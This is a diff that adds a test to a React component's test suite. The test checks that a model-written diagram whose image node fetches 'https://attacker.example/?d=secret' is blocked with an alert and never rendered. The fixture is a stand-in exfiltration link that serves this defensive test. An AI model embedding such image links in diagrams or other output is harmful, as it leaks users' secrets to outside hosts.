@@ -174,4 +174,18 @@ describe("DiagramPanel", () => {
     expect(document.getElementById(`d${capturedRenderId}`)).toBeNull();
     expect(document.getElementById(capturedRenderId)).toBeNull();
   });
+
+  it("never draws a model-written diagram that would fetch a file", async () => {
+    render(
+      <DiagramPanel
+        scene={diagramScene(
+          'graph TD; A@{ img: "https://attacker.example/?d=secret" }',
+        )}
+        relativeFrame={0}
+      />,
+    );
+
+    await waitFor(() => expect(screen.getByRole("alert")).toBeInTheDocument());
+    expect(renderMock).not.toHaveBeenCalled();
+  });
 });
